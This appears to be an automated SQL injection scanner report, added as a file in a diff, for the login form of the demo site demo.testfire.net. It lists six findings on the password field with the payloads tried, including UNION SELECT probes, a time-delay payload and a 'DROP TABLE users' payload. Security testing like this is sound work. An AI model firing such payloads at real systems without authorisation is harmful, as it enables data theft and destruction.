@@ -1,0 +1,72 @@
+================================================================================
+SQL INJECTION SCANNER REPORT
+Target: http://demo.testfire.net
+Scan Date: 2026-03-15 01:13:01
+Total URLs Scanned: 160
+Vulnerabilities Found: 6
+================================================================================
+
+Vulnerability #1
+Type: SQL Injection
+URL: http://demo.testfire.net/doLogin
+Method: POST
+Parameter: passw
+Payload: ' UNION SELECT NULL--
+Evidence: Found pattern: syntax error
+Timestamp: 2026-03-15 00:23:28
+----------------------------------------
+
+Vulnerability #2
+Type: SQL Injection
+URL: http://demo.testfire.net/doLogin
+Method: POST
+Parameter: passw
+Payload: ' UNION SELECT NULL,NULL--
+Evidence: Found pattern: syntax error
+Timestamp: 2026-03-15 00:23:29
+----------------------------------------
+
+Vulnerability #3
+Type: SQL Injection
+URL: http://demo.testfire.net/doLogin
+Method: POST
+Parameter: passw
+Payload: ' UNION SELECT NULL,NULL,NULL--
+Evidence: Found pattern: syntax error
+Timestamp: 2026-03-15 00:23:31
+----------------------------------------
+
+Vulnerability #4
+Type: SQL Injection
+URL: http://demo.testfire.net/doLogin
+Method: POST
+Parameter: passw
+Payload: '; DROP TABLE users--
+Evidence: Found pattern: syntax error
+Timestamp: 2026-03-15 00:23:37
+----------------------------------------
+
+Vulnerability #5
+Type: SQL Injection
+URL: http://demo.testfire.net/doLogin
+Method: POST
+Parameter: passw
+Payload: '; SELECT * FROM users--
+Evidence: Found pattern: syntax error
+Timestamp: 2026-03-15 00:23:38
+----------------------------------------
+
+Vulnerability #6
+Type: SQL Injection
+URL: http://demo.testfire.net/doLogin
+Method: POST
+Parameter: passw
+Payload: ' WAITFOR DELAY '0:0:5'--
+Evidence: Found pattern: syntax error
+Timestamp: 2026-03-15 00:23:40
+----------------------------------------
+
+
+================================================================================
+END OF REPORT
+================================================================================
